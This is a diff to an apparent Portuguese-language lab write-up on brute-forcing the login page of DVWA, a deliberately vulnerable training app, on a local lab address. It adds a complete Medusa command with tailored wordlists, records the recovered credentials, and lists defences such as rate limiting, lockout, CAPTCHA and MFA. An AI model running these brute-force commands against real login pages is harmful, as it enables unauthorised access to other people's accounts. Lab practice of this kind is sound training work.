@@ -23,6 +23,18 @@ usado o usuario user e a senha 123
 aberto a barra de navegador ao clicar com o botao de login com o uusuario e sennha ele mostra o login e senha e que o login falhou.
 No terminal do kali usado os comandos **echo -e "123456\npassword\nquerty\nmsfadmin" > pass.txt´** para criar lista de senhas
 e usado o comando **echo -e "users\nmsfadmin\nadmin\nroot" >users.txt** para criar lista de usuarios.
+tentando fazer login no dywa.
+utilizando o comando no terminal **medusa -h 192.168.56.102 -U users.txt -P pass.txt -M http \
+-m PAGE:'/dvwa/login.php' \
+-m FORM:'username^USER^&oassword=^PASS^&Login=Login' \
+-m 'FAIL=Login failed' -t 6**  o resultado do comando da account a found e password sucess.
+login: admin senha: password
+para eviar acesso web com medusa para mitigar adicionar limites de tentativas por ip.bloqueio temporario apos varias tentativas,utilizar capcha,autentificação multi fator,monitoramento de logs com alertas.
+
+******************************************************************************************************************************************
+
+
+
 
 
 
